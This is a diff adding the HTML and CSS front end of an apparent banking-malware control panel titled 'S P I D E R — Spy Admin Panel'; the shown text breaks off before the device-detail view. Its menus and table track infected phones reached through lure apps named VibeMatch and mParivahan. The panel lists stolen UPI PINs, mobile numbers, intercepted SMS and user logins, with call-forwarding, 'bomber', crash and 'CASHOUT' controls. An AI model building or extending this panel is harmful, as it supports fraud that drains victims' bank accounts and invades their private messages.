@@ -1,0 +1,2784 @@
+<!DOCTYPE html>
+<html lang="en" data-bs-theme="dark" data-layout-mode="detached" data-sidenav-size="default" data-menu-color="dark">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>S P I D E R — Spy Admin Panel</title>
+    <link rel="shortcut icon" href="assets/images/favicon.svg">
+
+    <!-- Theme Configuration -->
+    <script>
+        try {
+            const saved = sessionStorage.getItem("__ADMINTO_CONFIG__");
+            let theme = "dark";
+            if (saved) {
+                try { theme = JSON.parse(saved).theme || "dark"; } catch(e){}
+            }
+            sessionStorage.setItem("__ADMINTO_CONFIG__", JSON.stringify({
+                theme: theme,
+                layout: { mode: "detached" },
+                topbar: { color: theme },
+                menu: { color: theme },
+                sidenav: { size: "default" }
+            }));
+            document.documentElement.setAttribute('data-bs-theme', theme);
+            document.documentElement.setAttribute('data-menu-color', theme);
+            document.documentElement.setAttribute('data-topbar-color', theme);
+        } catch(e){}
+    </script>
+
+    <!-- Theme Config Js -->
+    <script src="assets/js/config.js"></script>
+
+    <!-- Vendor css -->
+    <link href="assets/css/vendor.min.css" rel="stylesheet" type="text/css" />
+
+    <!-- App css -->
+    <link href="assets/css/app.min.css" rel="stylesheet" type="text/css" id="app-style" />
+
+    <!-- Icons css -->
+    <link href="assets/css/icons.min.css" rel="stylesheet" type="text/css" />
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@600;700&family=Rajdhani:wght@600&display=swap" rel="stylesheet">
+    <script src="https://code.iconify.design/iconify-icon/1.0.7/iconify-icon.min.js"></script>
+
+    <!-- SweetAlert2 css -->
+    <link href="assets/vendor/sweetalert2/sweetalert2.min.css" rel="stylesheet" type="text/css" />
+
+    <style>
+        @keyframes pulse {
+            0% { box-shadow: 0 0 0 0 rgba(220, 38, 38, 0.7); }
+            70% { box-shadow: 0 0 0 6px rgba(220, 38, 38, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(220, 38, 38, 0); }
+        }
+        @keyframes pulsegreen {
+            0% { box-shadow: 0 0 0 0 rgba(40, 167, 69, 0.7); }
+            70% { box-shadow: 0 0 0 6px rgba(40, 167, 69, 0); }
+            100% { box-shadow: 0 0 0 0 rgba(40, 167, 69, 0); }
+        }
+        .bg-danger.noti-count { animation: pulse 2s infinite; }
+        .tab-content-view { display: none; }
+        .tab-content-view.active { display: block; }
+        .cursor-pointer { cursor: pointer; }
+        .side-nav-link { cursor: pointer; }
+
+        /* ======================================================= */
+        /* DARK THEME [data-bs-theme="dark"]                       */
+        /* ======================================================= */
+        [data-bs-theme="dark"] body,
+        [data-bs-theme="dark"] .wrapper,
+        [data-bs-theme="dark"] .page-content {
+            background-color: #0c1017 !important;
+            color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="dark"] .card {
+            background-color: #141c2c !important;
+            border: 1px solid rgba(255, 255, 255, 0.08) !important;
+            color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="dark"] .card-header {
+            background-color: transparent !important;
+            border-bottom: 1px solid rgba(255, 255, 255, 0.06) !important;
+            color: #f8fafc !important;
+        }
+
+        [data-bs-theme="dark"] .card-footer {
+            background-color: transparent !important;
+            border-top: 1px solid rgba(255, 255, 255, 0.06) !important;
+            color: #94a3b8 !important;
+        }
+
+        [data-bs-theme="dark"] .app-topbar,
+        [data-bs-theme="dark"] .sidenav-menu {
+            background-color: #111726 !important;
+            border-color: rgba(255, 255, 255, 0.07) !important;
+        }
+
+        [data-bs-theme="dark"] #spider-top-title {
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] #floating-clock {
+            color: #facc15 !important;
+        }
+
+        [data-bs-theme="dark"] .nav-tabs .nav-link {
+            color: #94a3b8 !important;
+            font-weight: 600 !important;
+            border: none !important;
+            border-bottom: 2px solid transparent !important;
+            padding: 8px 16px !important;
+            font-size: 13px !important;
+            letter-spacing: 0.5px !important;
+        }
+
+        [data-bs-theme="dark"] .nav-tabs .nav-link.active {
+            color: #38bdf8 !important;
+            background: transparent !important;
+            border-bottom: 2px solid #38bdf8 !important;
+        }
+
+        [data-bs-theme="dark"] .table {
+            color: #e2e8f0 !important;
+            border-color: rgba(255, 255, 255, 0.06) !important;
+        }
+
+        [data-bs-theme="dark"] .table thead th {
+            background-color: #1a233a !important;
+            color: #94a3b8 !important;
+            border-color: rgba(255, 255, 255, 0.08) !important;
+        }
+
+        [data-bs-theme="dark"] .table tbody td {
+            background-color: transparent !important;
+            border-color: rgba(255, 255, 255, 0.05) !important;
+            color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="dark"] .table-striped > tbody > tr:nth-of-type(odd) > * {
+            background-color: rgba(255, 255, 255, 0.02) !important;
+            color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="dark"] .table-hover > tbody > tr:hover > * {
+            background-color: rgba(255, 255, 255, 0.04) !important;
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] .form-control,
+        [data-bs-theme="dark"] .form-select {
+            background-color: #141c2c !important;
+            color: #f8fafc !important;
+            border-color: rgba(255, 255, 255, 0.15) !important;
+        }
+
+        [data-bs-theme="dark"] .input-group-text {
+            background-color: #1a233a !important;
+            color: #94a3b8 !important;
+            border-color: rgba(255, 255, 255, 0.15) !important;
+        }
+
+        [data-bs-theme="dark"] #dash-top-control-bar {
+            background: rgba(255, 255, 255, 0.03) !important;
+            border: 1px solid rgba(255, 255, 255, 0.08) !important;
+        }
+
+        [data-bs-theme="dark"] #d-title {
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] .device-spec-label {
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] .device-spec-val {
+            color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="dark"] .msg-card {
+            background: rgba(255, 255, 255, 0.03) !important;
+            border-color: rgba(255, 255, 255, 0.08) !important;
+        }
+
+        [data-bs-theme="dark"] .msg-sender-title {
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] .msg-date-text {
+            color: #94a3b8 !important;
+        }
+
+        [data-bs-theme="dark"] .msg-body-text {
+            color: #f1f5f9 !important;
+        }
+
+        [data-bs-theme="dark"] .bomber-card {
+            background: rgba(20, 28, 44, 0.85) !important;
+            border: 1px solid rgba(255, 255, 255, 0.1) !important;
+            backdrop-filter: blur(12px);
+        }
+
+        [data-bs-theme="dark"] .bomber-text {
+            color: #ffffff !important;
+        }
+
+        [data-bs-theme="dark"] .financial-summary-card {
+            background: rgba(20, 22, 40, 0.9);
+            border: 1px solid rgba(255, 255, 255, 0.08);
+            border-radius: 16px;
+            backdrop-filter: blur(14px);
+            padding: 20px;
+            color: #e4e7ef;
+        }
+
+        [data-bs-theme="dark"] .swal2-popup {
+            background: #141c2c !important;
+            color: #cbd5e1 !important;
+            border: 1px solid rgba(255, 255, 255, 0.1) !important;
+        }
+        [data-bs-theme="dark"] .swal2-title,
+        [data-bs-theme="dark"] .swal2-html-container {
+            color: #f8fafc !important;
+        }
+        [data-bs-theme="dark"] .swal2-input {
+            background-color: #0c1017 !important;
+            color: #ffffff !important;
+            border-color: rgba(255, 255, 255, 0.15) !important;
+        }
+
+        /* Dark Theme Button Variants */
+        [data-bs-theme="dark"] .btn-act-refresh {
+            background: #1e293b !important;
+            border: 1px solid #475569 !important;
+            color: #93c5fd !important;
+        }
+        [data-bs-theme="dark"] .btn-act-refresh:hover { background: #334155 !important; color: #fff !important; }
+
+        [data-bs-theme="dark"] .btn-act-sendsms,
+        [data-bs-theme="dark"] .btn-act-forward {
+            background: #1e293b !important;
+            border: 1px solid #475569 !important;
+            color: #e2e8f0 !important;
+        }
+        [data-bs-theme="dark"] .btn-act-sendsms:hover,
+        [data-bs-theme="dark"] .btn-act-forward:hover { background: #334155 !important; }
+
+        [data-bs-theme="dark"] .btn-act-trace {
+            background: rgba(14, 116, 144, 0.2) !important;
+            border: 1.5px solid #0284c7 !important;
+            color: #38bdf8 !important;
+        }
+        [data-bs-theme="dark"] .btn-act-trace:hover { background: #0284c7 !important; color: #fff !important; }
+
+        [data-bs-theme="dark"] .btn-act-attack {
+            background: rgba(234, 179, 8, 0.08) !important;
+            border: 1.5px solid #eab308 !important;
+            color: #facc15 !important;
+        }
+        [data-bs-theme="dark"] .btn-act-attack:hover { background: #eab308 !important; color: #0f172a !important; }
+
+        [data-bs-theme="dark"] .btn-act-hold {
+            border: 1px solid #eab308 !important;
+            background: rgba(234, 179, 8, 0.08) !important;
+            color: #facc15 !important;
+        }
+        [data-bs-theme="dark"] .btn-act-error {
+            border: 1px solid #ef4444 !important;
+            background: rgba(239, 68, 68, 0.08) !important;
+            color: #f87171 !important;
+        }
+        [data-bs-theme="dark"] .btn-act-ok {
+            border: 1px solid #22c55e !important;
+            background: rgba(34, 197, 94, 0.08) !important;
+            color: #4ade80 !important;
+        }
+
+        /* ======================================================= */
+        /* LIGHT THEME [data-bs-theme="light"]                     */
+        /* ======================================================= */
+        [data-bs-theme="light"] body,
+        [data-bs-theme="light"] .wrapper,
+        [data-bs-theme="light"] .page-content {
+            background-color: #f4f6fa !important;
+            color: #334155 !important;
+        }
+
+        [data-bs-theme="light"] .card {
+            background-color: #ffffff !important;
+            border: 1px solid #e2e8f0 !important;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.05) !important;
+            color: #334155 !important;
+        }
+
+        [data-bs-theme="light"] .card-header {
+            background-color: #ffffff !important;
+            border-bottom: 1px solid #f1f5f9 !important;
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .card-header .header-title,
+        [data-bs-theme="light"] .card-body h4,
+        [data-bs-theme="light"] .card-body h5,
+        [data-bs-theme="light"] .card-body h3 {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .card-footer {
+            background-color: #ffffff !important;
+            border-top: 1px solid #f1f5f9 !important;
+            color: #64748b !important;
+        }
+
+        [data-bs-theme="light"] .app-topbar {
+            background-color: #ffffff !important;
+            border-bottom: 1px solid #e2e8f0 !important;
+            box-shadow: 0 1px 4px rgba(0, 0, 0, 0.03) !important;
+        }
+
+        [data-bs-theme="light"] .sidenav-menu {
+            background-color: #ffffff !important;
+            border-right: 1px solid #e2e8f0 !important;
+            box-shadow: 0 0 10px rgba(0, 0, 0, 0.02) !important;
+        }
+
+        [data-bs-theme="light"] .side-nav-link {
+            color: #475569 !important;
+        }
+
+        [data-bs-theme="light"] .side-nav-link:hover,
+        [data-bs-theme="light"] .side-nav-item.active > .side-nav-link {
+            color: #0284c7 !important;
+            background: #f1f5f9 !important;
+        }
+
+        [data-bs-theme="light"] .side-nav-title {
+            color: #94a3b8 !important;
+        }
+
+        [data-bs-theme="light"] .sub-menu .side-nav-link {
+            color: #64748b !important;
+        }
+        [data-bs-theme="light"] .sub-menu .side-nav-link:hover {
+            color: #0284c7 !important;
+        }
+
+        [data-bs-theme="light"] #spider-top-title {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] #floating-clock {
+            color: #b45309 !important;
+        }
+
+        [data-bs-theme="light"] .nav-tabs .nav-link {
+            color: #64748b !important;
+            font-weight: 600 !important;
+            border: none !important;
+            border-bottom: 2px solid transparent !important;
+            padding: 8px 16px !important;
+            font-size: 13px !important;
+            letter-spacing: 0.5px !important;
+        }
+
+        [data-bs-theme="light"] .nav-tabs .nav-link.active {
+            color: #0284c7 !important;
+            background: transparent !important;
+            border-bottom: 2px solid #0284c7 !important;
+        }
+
+        [data-bs-theme="light"] .table {
+            color: #334155 !important;
+            border-color: #e2e8f0 !important;
+        }
+
+        [data-bs-theme="light"] .table thead th {
+            background-color: #f8fafc !important;
+            color: #475569 !important;
+            border-color: #e2e8f0 !important;
+        }
+
+        [data-bs-theme="light"] .table tbody td {
+            background-color: transparent !important;
+            border-color: #f1f5f9 !important;
+            color: #1e293b !important;
+        }
+
+        [data-bs-theme="light"] .table-striped > tbody > tr:nth-of-type(odd) > * {
+            background-color: #fcfcfd !important;
+            color: #1e293b !important;
+        }
+
+        [data-bs-theme="light"] .table-hover > tbody > tr:hover > * {
+            background-color: #f1f5f9 !important;
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .form-control,
+        [data-bs-theme="light"] .form-select {
+            background-color: #ffffff !important;
+            color: #0f172a !important;
+            border-color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="light"] .input-group-text {
+            background-color: #f8fafc !important;
+            color: #475569 !important;
+            border-color: #cbd5e1 !important;
+        }
+
+        [data-bs-theme="light"] #dash-top-control-bar {
+            background: #ffffff !important;
+            border: 1px solid #e2e8f0 !important;
+            box-shadow: 0 1px 3px rgba(0, 0, 0, 0.04) !important;
+        }
+
+        [data-bs-theme="light"] #d-title {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .device-spec-label {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .device-spec-val {
+            color: #334155 !important;
+        }
+
+        [data-bs-theme="light"] .msg-card {
+            background: #f8fafc !important;
+            border-color: #e2e8f0 !important;
+        }
+
+        [data-bs-theme="light"] .msg-sender-title {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .msg-date-text {
+            color: #64748b !important;
+        }
+
+        [data-bs-theme="light"] .msg-body-text {
+            color: #334155 !important;
+        }
+
+        [data-bs-theme="light"] .bomber-card {
+            background: #ffffff !important;
+            border: 1px solid #e2e8f0 !important;
+            box-shadow: 0 10px 25px -5px rgba(0, 0, 0, 0.1) !important;
+        }
+
+        [data-bs-theme="light"] .bomber-text {
+            color: #0f172a !important;
+        }
+
+        [data-bs-theme="light"] .financial-summary-card {
+            background: #ffffff;
+            border: 1px solid #e2e8f0;
+            border-radius: 16px;
+            box-shadow: 0 4px 6px -1px rgba(0,0,0,0.05);
+            padding: 20px;
+            color: #1e293b;
+        }
+
+        /* Light Theme Button Variants */
+        [data-bs-theme="light"] .btn-act-refresh {
+            background: #f8fafc !important;
+            border: 1px solid #cbd5e1 !important;
+            color: #0284c7 !important;
+        }
+        [data-bs-theme="light"] .btn-act-refresh:hover { background: #0284c7 !important; color: #fff !important; }
+
+        [data-bs-theme="light"] .btn-act-sendsms,
+        [data-bs-theme="light"] .btn-act-forward {
+            background: #f8fafc !important;
+            border: 1px solid #cbd5e1 !important;
+            color: #334155 !important;
+        }
+        [data-bs-theme="light"] .btn-act-sendsms:hover,
+        [data-bs-theme="light"] .btn-act-forward:hover { background: #e2e8f0 !important; }
+
+        [data-bs-theme="light"] .btn-act-trace {
+            background: rgba(2, 132, 199, 0.08) !important;
+            border: 1.5px solid #0284c7 !important;
+            color: #0284c7 !important;
+        }
+        [data-bs-theme="light"] .btn-act-trace:hover { background: #0284c7 !important; color: #fff !important; }
+
+        [data-bs-theme="light"] .btn-act-attack {
+            background: rgba(245, 158, 11, 0.08) !important;
+            border: 1.5px solid #d97706 !important;
+            color: #b45309 !important;
+        }
+        [data-bs-theme="light"] .btn-act-attack:hover { background: #d97706 !important; color: #fff !important; }
+
+        [data-bs-theme="light"] .btn-act-hold {
+            border: 1px solid #d97706 !important;
+            background: rgba(245, 158, 11, 0.08) !important;
+            color: #b45309 !important;
+        }
+        [data-bs-theme="light"] .btn-act-error {
+            border: 1px solid #dc2626 !important;
+            background: rgba(239, 68, 68, 0.08) !important;
+            color: #dc2626 !important;
+        }
+        [data-bs-theme="light"] .btn-act-ok {
+            border: 1px solid #16a34a !important;
+            background: rgba(34, 197, 94, 0.08) !important;
+            color: #16a34a !important;
+        }
+
+        /* ======================================================= */
+        /* SHARED SOLID ACTION BUTTONS (Vibrant across themes)      */
+        /* ======================================================= */
+        .btn-act-ping {
+            background: #06b6d4 !important;
+            border: 1px solid #06b6d4 !important;
+            color: #ffffff !important;
+            font-weight: 600 !important;
+            font-size: 13px !important;
+            border-radius: 6px !important;
+            padding: 5px 14px !important;
+        }
+        .btn-act-ping:hover { background: #0891b2 !important; }
+
+        .btn-act-wrongpin {
+            background: rgba(239, 68, 68, 0.16) !important;
+            border: 1px solid rgba(239, 68, 68, 0.45) !important;
+            color: #fca5a5 !important;
+            font-weight: 700 !important;
+            font-size: 13px !important;
+            border-radius: 6px !important;
+            padding: 5px 14px !important;
+        }
+        .btn-act-wrongpin:hover { background: #ef4444 !important; color: #ffffff !important; }
+
+        .btn-act-smsreupload {
+            background: #22c55e !important;
+            border: 1px solid #22c55e !important;
+            color: #ffffff !important;
+            font-weight: 600 !important;
+            font-size: 13px !important;
+            border-radius: 6px !important;
+            padding: 5px 14px !important;
+        }
+        .btn-act-smsreupload:hover { background: #16a34a !important; }
+
+        .btn-act-crash {
+            background: #ef4444 !important;
+            border: 1px solid #ef4444 !important;
+            color: #ffffff !important;
+            font-weight: 600 !important;
+            font-size: 13px !important;
+            border-radius: 6px !important;
+            padding: 5px 14px !important;
+        }
+        .btn-act-crash:hover { background: #dc2626 !important; }
+
+        .btn-act-delete {
+            background: #ea580c !important;
+            border: 1px solid #ea580c !important;
+            color: #ffffff !important;
+            font-weight: 700 !important;
+            font-size: 13px !important;
+            border-radius: 6px !important;
+            padding: 5px 14px !important;
+        }
+        .btn-act-delete:hover { background: #c2410c !important; }
+
+        .btn-act-star {
+            background: #06b6d4 !important;
+            border: 1px solid #06b6d4 !important;
+            color: #ffffff !important;
+            border-radius: 6px !important;
+            padding: 4px 10px !important;
+            font-size: 16px !important;
+        }
+        .btn-act-star:hover { background: #0891b2 !important; }
+    </style>
+</head>
+
+<body class="text-uppercase">
+    <!-- Begin page -->
+    <div class="wrapper">
+
+        <!-- ============================================================== -->
+        <!-- Topbar Start (Original topbar.php) -->
+        <!-- ============================================================== -->
+        <header class="app-topbar" id="header" style="display:flex;align-items:center;justify-content:center;position:relative;height:64px;">
+            <!-- Left side buttons -->
+            <div style="position:absolute;left:12px;display:flex;align-items:center;gap:8px;">
+                <button class="sidenav-toggle-button px-2" id="marecdibtn2" onclick="toggleSidebar()">
+                    <i class="ri-menu-5-line fs-24"></i>
+                </button>
+            </div>
+
+            <!-- Centered Logo + Text -->
+            <div style="display:flex;align-items:center;gap:10px;">
+                <a href="javascript:void(0)" onclick="navigateTo('dashboard')" class="logo" style="display:flex;align-items:center;gap:10px;text-decoration:none;">
+                    <img src="assets/images/1.svg" alt="logo" style="height:62px;" id="spider-top-logo">
+                    <span id="spider-top-title" style="font-family: 'Orbitron', 'Rajdhani', 'Segoe UI', sans-serif; font-size: 38px; font-weight: 700; letter-spacing: 4px;">
+                        S P I D E R
+                    </span>
+                </a>
+            </div>
+
+            <!-- Right side Live Clock -->
+            <div style="position:absolute;right:18px;display:flex;align-items:center;gap:15px;">
+                <div id="floating-clock" style="font-size:24px; font-weight:700; font-family:'Orbitron','DM Sans',sans-serif; letter-spacing:1px;">
+                    --:--:--
+                </div>
+            </div>
+        </header>
+        <!-- Topbar End -->
+
+        <!-- ============================================================== -->
+        <!-- Sidenav Menu Start (Original sidenav.php with DROPDOWNS) -->
+        <!-- ============================================================== -->
+        <div class="sidenav-menu" id="sidenav-menu" style="display:flex;flex-direction:column;height:100%;">
+            <!-- Brand Logo -->
+            <a href="javascript:void(0)" onclick="navigateTo('dashboard')" class="logo text-center py-2">
+                <span class="logo-light">
+                    <span class="logo-lg"><img src="assets/images/favicon.svg" style="height: 50px;" alt="logo"></span>
+                </span>
+            </a>
+
+            <!-- Sidebar Menu Toggle Button -->
+            <button class="sidenav-toggle-button" id="marecdibtn" onclick="toggleSidebar()">
+                <i class="ri-menu-5-line fs-20"></i>
+            </button>
+
+            <div data-simplebar style="height: calc(100% - 120px);">
+                <ul class="side-nav">
+                    <!-- DASHBOARD -->
+                    <li class="side-nav-item" id="nav-dashboard">
+                        <a href="javascript:void(0)" onclick="navigateTo('dashboard')" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/dash.svg" alt="DASHBOARD" width="30px"></span>
+                            <span class="menu-text"> DASHBOARD </span>
+                        </a>
+                    </li>
+
+                    <!-- NOTIFICATIONS -->
+                    <li class="side-nav-item" id="nav-notifications">
+                        <a href="javascript:void(0)" onclick="navigateTo('notifications')" class="side-nav-link">
+                            <div class="d-flex align-items-start">
+                                <span class="menu-icon">
+                                    <img src="assets/images/noti.svg" alt="notifications" width="30px">
+                                </span>
+                                <div class="ms-2 d-flex flex-column">
+                                    <span class="menu-text">NOTIFICATIONS</span>
+                                    <span class="text-center rounded-1 text-white fs-6 bg-danger noti-count mt-1" id="noti-badge">0</span>
+                                </div>
+                            </div>
+                        </a>
+                    </li>
+
+                    <li class="side-nav-title mt-2">DEVICES</li>
+
+                    <!-- UPI DROPDOWN -->
+                    <li class="side-nav-item" id="nav-upi">
+                        <a data-bs-toggle="collapse" href="#sidebarContacts" aria-expanded="false" aria-controls="sidebarContacts" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/phone-banking.png" alt="UPI" width="30px"></span>
+                            <span class="menu-text"> UPI</span>
+                            <span class="menu-arrow"></span>
+                        </a>
+                        <div class="collapse" id="sidebarContacts">
+                            <ul class="sub-menu">
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('upi', {source:'All'})" class="side-nav-link">
+                                        <span class="menu-text">ALL</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('upi', {source:'VibeMatch'})" class="side-nav-link">
+                                        <span class="menu-text">VIBEMATCH</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('upi', {source:'mParivahan'})" class="side-nav-link">
+                                        <span class="menu-text">MAPARIVAHAN</span>
+                                    </a>
+                                </li>
+                            </ul>
+                        </div>
+                    </li>
+
+                    <!-- CARD DROPDOWN -->
+                    <li class="side-nav-item" id="nav-card">
+                        <a data-bs-toggle="collapse" href="#sidebarrContacts" aria-expanded="false" aria-controls="sidebarrContacts" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/mobile-banking.png" alt="CARD" width="30px"></span>
+                            <span class="menu-text"> CARD</span>
+                            <span class="menu-arrow"></span>
+                        </a>
+                        <div class="collapse" id="sidebarrContacts">
+                            <ul class="sub-menu">
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('sms')" class="side-nav-link">
+                                        <span class="menu-text">ALL SMS</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('sms', {source:'VibeMatch'})" class="side-nav-link">
+                                        <span class="menu-text">VIBEMATCH SMS</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('sms', {source:'mParivahan'})" class="side-nav-link">
+                                        <span class="menu-text">MAPARIVAHAN SMS</span>
+                                    </a>
+                                </li>
+                            </ul>
+                        </div>
+                    </li>
+
+                    <!-- CASHOUT -->
+                    <li class="side-nav-item" id="nav-cashout">
+                        <a href="javascript:void(0)" onclick="navigateTo('upi', {pinned:'Pinned'})" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/cashout.svg" alt="cashout" width="30px"></span>
+                            <span class="menu-text"> CASHOUT </span>
+                        </a>
+                    </li>
+
+                    <!-- UNINSTALLED -->
+                    <li class="side-nav-item" id="nav-uninstalled">
+                        <a href="javascript:void(0)" onclick="navigateTo('uninstalled')" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/delete.png" alt="uninstalled" width="30px"></span>
+                            <span class="menu-text"> UNINSTALLED </span>
+                        </a>
+                    </li>
+
+                    <!-- PROTECTED DROPDOWN -->
+                    <li class="side-nav-item" id="nav-protected">
+                        <a data-bs-toggle="collapse" href="#sidebarProtected" aria-expanded="false" aria-controls="sidebarProtected" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/prot.svg" alt="protected" width="30px"></span>
+                            <span class="menu-text"> PROTECTED </span>
+                            <span class="menu-arrow"></span>
+                        </a>
+                        <div class="collapse" id="sidebarProtected">
+                            <ul class="sub-menu">
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('dashboard')" class="side-nav-link">
+                                        <span class="menu-text">DASHBOARD</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('logins')" class="side-nav-link">
+                                        <span class="menu-text">USER LOGINS</span>
+                                    </a>
+                                </li>
+                                <li class="side-nav-item">
+                                    <a href="javascript:void(0)" onclick="navigateTo('bomber')" class="side-nav-link">
+                                        <span class="menu-text">BOMBER</span>
+                                    </a>
+                                </li>
+                            </ul>
+                        </div>
+                    </li>
+
+                    <!-- UPLOAD APP -->
+                    <li class="side-nav-item" id="nav-upload">
+                        <a href="javascript:void(0)" onclick="showToast('Upload feature available via admin APK manager', 'info')" class="side-nav-link">
+                            <span class="menu-icon"><img src="assets/images/upload.svg" alt="upload" width="30px"></span>
+                            <span class="menu-text"> UPLOAD APP </span>
+                        </a>
+                    </li>
+                </ul>
+            </div>
+
+            <!-- Sidenav Footer -->
+            <div class="sidenav-footer p-3 text-center border-top border-secondary">
+                <div class="d-flex justify-content-between align-items-center">
+                    <button id="light-dark-mode" type="button" class="btn btn-sm btn-outline-secondary" onclick="handleThemeToggle(event)">
+                        <i class="ri-moon-line"></i>
+                    </button>
+                    <span class="badge bg-success">ONLINE</span>
+                    <a href="javascript:void(0)" onclick="location.reload()" title="Refresh" class="text-danger fs-18">
+                        <i class="ti ti-refresh"></i>
+                    </a>
+                </div>
+            </div>
+        </div>
+        <!-- Sidenav Menu End -->
+
+        <!-- ============================================================== -->
+        <!-- Start Page Content here -->
+        <!-- ============================================================== -->
+        <div class="page-content">
+            <div class="page-container p-3">
+
+
+
+                <!-- VIEW 2: UPI (Original upi.php) -->
+                <div id="view-upi" class="tab-content-view">
+                    <div class="card">
+                        <div class="card-header d-flex justify-content-between align-items-center flex-wrap gap-2">
+                            <div class="header-title d-flex align-items-center">
+                                <img src="assets/images/phone-banking.png" width="30" alt="UPI" class="me-2">
+                                <h4 class="mb-0 text-uppercase fw-bolder border border-2 p-1 px-2 rounded-2">UPI</h4>
+                            </div>
+
+                            <form id="upi-filter-form" class="d-flex flex-wrap gap-2 align-items-center p-1" onsubmit="event.preventDefault(); onUpiFilterChange();">
+                                <button type="button" class="btn btn-danger btn-sm" id="deleteSelectedBtn" onclick="deleteSelectedDevices()" title="Delete Selected">
+                                    <i class="ti ti-trash"></i>
+                                </button>
+
+                                <select id="upi-source" class="form-select form-select-sm" style="width: auto;" onchange="onUpiFilterChange()">
+                                    <option value="All">All</option>
+                                    <option value="VibeMatch">VibeMatch</option>
+                                    <option value="mParivahan">mParivahan</option>
+                                </select>
+
+                                <select id="upi-status" class="form-select form-select-sm" style="width: auto;" onchange="onUpiFilterChange()">
+                                    <option value="All">ALL</option>
+                                    <option value="Online">Online</option>
+                                    <option value="Offline">Offline</option>
+                                </select>
+
+                                <select id="upi-note" class="form-select form-select-sm" style="width: 150px;" onchange="onUpiFilterChange()">
+                                    <option value="All">All Notes</option>
+                                    <option value="Wrong Pin">Wrong Pin</option>
+                                    <option value="APP DELETED">APP DELETED</option>
+                                    <option value="Call Forward Active">Call Forward Active</option>
+                                    <option value="Ping Flag Active">Ping Flag Active</option>
+                                    <option value="Crashed">Crashed</option>
+                                </select>
+
+                                <select id="upi-pin" class="form-select form-select-sm" style="width: auto;" onchange="onUpiFilterChange()">
+                                    <option value="All">All PINs</option>
+                                    <option value="With Pin">With Pin</option>
+                                    <option value="No Pin">No Pin</option>
+                                </select>
+
+                                <select id="upi-pinned" class="form-select form-select-sm" style="width: auto;" onchange="onUpiFilterChange()">
+                                    <option value="All">All Stars</option>
+                                    <option value="Pinned">Pinned</option>
+                                    <option value="Not Pinned">Not Pinned</option>
+                                </select>
+
+                                <div class="input-group input-group-sm" style="width: 250px;">
+                                    <span class="input-group-text"><i class="ti ti-search"></i></span>
+                                    <input type="text" id="upi-search" class="form-control form-control-sm" placeholder="DEVICE ID / NOTE / NUMBER" oninput="debounce(onUpiFilterChange, 300)">
+                                </div>
+                            </form>
+                        </div>
+
+                        <div class="card-body p-0">
+                            <div class="table-responsive-lg">
+                                <table class="table table-striped align-middle mb-0">
+                                    <thead class="table-light text-uppercase bg-primary">
+                                        <tr>
+                                            <th><input type="checkbox" id="selectAll" onclick="toggleSelectAll(this)"></th>
+                                            <th><i class="ti ti-device-mobile text-primary me-1"></i> DEVICE ID</th>
+                                            <th><i class="ti ti-apps text-info me-1"></i> APP</th>
+                                            <th><i class="ti ti-activity text-success me-1"></i> STATUS</th>
+                                            <th><i class="ti ti-phone text-secondary me-1"></i> MOBILE</th>
+                                            <th><i class="ti ti-lock text-warning me-1"></i> UPI PIN</th>
+                                            <th><i class="ti ti-clock text-info me-1"></i> LAST SEEN</th>
+                                            <th style="width:230px;"><i class="ti ti-note text-secondary me-1"></i> NOTE</th>
+                                            <th><i class="ti ti-calendar-plus text-primary me-1"></i> ADDED</th>
+                                            <th><i class="ti ti-settings text-danger me-1"></i> ACTIONS</th>
+                                        </tr>
+                                    </thead>
+                                    <tbody id="upi-tbody">
+                                        <tr><td colspan="10" class="text-center py-4">Loading connections...</td></tr>
+                                    </tbody>
+                                </table>
+                            </div>
+                        </div>
+
+                        <div class="card-footer d-flex justify-content-between align-items-center py-2">
+                            <span id="upi-page-info" class="text-muted fs-13">Showing page 1</span>
+                            <div>
+                                <button class="btn btn-sm btn-outline-secondary" id="upi-prev" onclick="changeUpiPage(-1)">Previous</button>
+                                <button class="btn btn-sm btn-outline-secondary ms-1" id="upi-next" onclick="changeUpiPage(1)">Next</button>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+
+                <!-- VIEW 3: DEVICE DETAILS / LIVE DASHBOARD (Original SPIDER Control Center) -->
